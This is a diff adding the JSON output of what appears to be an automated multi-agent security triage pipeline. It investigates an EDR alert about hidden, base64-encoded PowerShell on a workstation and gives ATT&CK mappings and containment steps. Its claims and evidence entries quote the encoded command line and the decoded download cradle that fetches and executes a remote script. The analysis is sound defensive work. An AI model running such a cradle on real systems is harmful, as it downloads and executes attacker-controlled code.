@@ -1,0 +1,448 @@
+{
+ "alert_id": "FRESH-05",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v2",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: payload_download; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "FRESH-05",
+  "severity": "high",
+  "summary": "Alert FRESH-05 reports that an EDR tool detected a hidden PowerShell process executing an encoded download cradle on host WS-SAL-27. Analysis confirms that explorer.exe launched powershell.exe with a hidden window and base64-encoded command line, which decoded to a script download via Net.WebClient and initiated an outbound connection to an external IP address.",
+  "claims": [
+   {
+    "text": "The alerting tool (AL-1) reported that hidden PowerShell with an encoded command made a web request.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "PowerShell was spawned by Explorer.exe on host WS-SAL-27 under user CORP\\nwhite with a base64-encoded command line.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-8"
+    ]
+   },
+   {
+    "text": "The PowerShell process started with a hidden window flag (-w hidden).",
+    "evidence_ids": [
+     "LN-3"
+    ]
+   },
+   {
+    "text": "Decoding the base64 command payload revealed a download cradle: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.250/s.ps1').",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "PowerShell established an outbound network connection to external IP address 198.51.100.250 on port 80.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-8"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1027.010",
+    "name": "Command Obfuscation",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1564.003",
+    "name": "Hidden Window",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-3",
+     "TI-3"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5",
+     "LN-6",
+     "TI-4"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-SAL-27 from the network to prevent further download activity or lateral movement.",
+   "Collect process memory and filesystem artifacts associated with user CORP\\nwhite and process PID 6300.",
+   "Block external IP address 198.51.100.250 at the network perimeter firewall and proxy controls.",
+   "Hunt across other endpoints for similar base64-encoded PowerShell download cradles and hidden window executions.",
+   "Tune EDR detection rules to flag hidden window PowerShell executions involving Net.WebClient download strings."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-SAL-27: 'Hidden PowerShell with an encoded command made a web request'. Description: 'Encoded command line followed by an HTTP connection.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: PowerShell with a base64-encoded command (hides what it runs); command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6300 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\nwhite; command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMA...'; 1 connections to 198.51.100.250:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: PowerShell started with a hidden window; command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: decoded the -EncodedCommand payload (decoded only, never run); decoded text \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.250/s.ps1')\"",
+    "tags": []
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: command downloads content from the network (in the decoded -EncodedCommand payload); command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.250:80 (no domain) x1 from pid [6300]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1027.010 'Command Obfuscation' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1564.003 'Hidden Window' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-4",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "FRESH-05",
+  "severity": "high",
+  "summary": "Alert FRESH-05 reports that an EDR tool detected a hidden PowerShell process executing an encoded download cradle on host WS-SAL-27. Analysis confirms that explorer.exe launched powershell.exe with a hidden window and base64-encoded command line, which decoded to a script download via Net.WebClient and initiated an outbound connection to an external IP address.",
+  "claims": [
+   {
+    "text": "The alerting tool (AL-1) reported that hidden PowerShell with an encoded command made a web request.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "PowerShell was spawned by Explorer.exe on host WS-SAL-27 under user CORP\\nwhite with a base64-encoded command line.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-8"
+    ]
+   },
+   {
+    "text": "The PowerShell process started with a hidden window flag (-w hidden).",
+    "evidence_ids": [
+     "LN-3"
+    ]
+   },
+   {
+    "text": "Decoding the base64 command payload revealed a download cradle: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.250/s.ps1').",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "PowerShell established an outbound network connection to external IP address 198.51.100.250 on port 80.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-8"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1027.010",
+    "name": "Command Obfuscation",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1564.003",
+    "name": "Hidden Window",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-3",
+     "TI-3"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5",
+     "LN-6",
+     "TI-4"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-SAL-27 from the network to prevent further download activity or lateral movement.",
+   "Collect process memory and filesystem artifacts associated with user CORP\\nwhite and process PID 6300.",
+   "Block external IP address 198.51.100.250 at the network perimeter firewall and proxy controls.",
+   "Hunt across other endpoints for similar base64-encoded PowerShell download cradles and hidden window executions.",
+   "Tune EDR detection rules to flag hidden window PowerShell executions involving Net.WebClient download strings."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-SAL-27: 'Hidden PowerShell with an encoded command made a web request'. Description: 'Encoded command line followed by an HTTP connection.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: PowerShell with a base64-encoded command (hides what it runs); command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6300 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\nwhite; command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMA...'; 1 connections to 198.51.100.250:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: PowerShell started with a hidden window; command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: decoded the -EncodedCommand payload (decoded only, never run); decoded text \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.250/s.ps1')\"",
+    "tags": []
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6300 powershell.exe: command downloads content from the network (in the decoded -EncodedCommand payload); command line 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdA...'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.250:80 (no domain) x1 from pid [6300]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1027.010 'Command Obfuscation' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1564.003 'Hidden Window' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-4",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped because no file was included in the alert."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Analyze process trees, command lines, network connections, and HTTP requests for alert FRESH-05 on host WS-SAL-27."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check alert history."
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "LN-8",
+  "TI-1",
+  "TI-2",
+  "TI-3",
+  "TI-4"
+ ],
+ "totals": {
+  "model_calls": 11,
+  "api_calls": 2,
+  "cached_calls": 9,
+  "tool_calls": 22,
+  "input_tokens": 35089,
+  "output_tokens": 3396,
+  "thinking_tokens": 0,
+  "total_tokens": 38485,
+  "estimated_cost_usd": 0.019016699999999997,
+  "wall_time_s": 9.617,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 2601,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
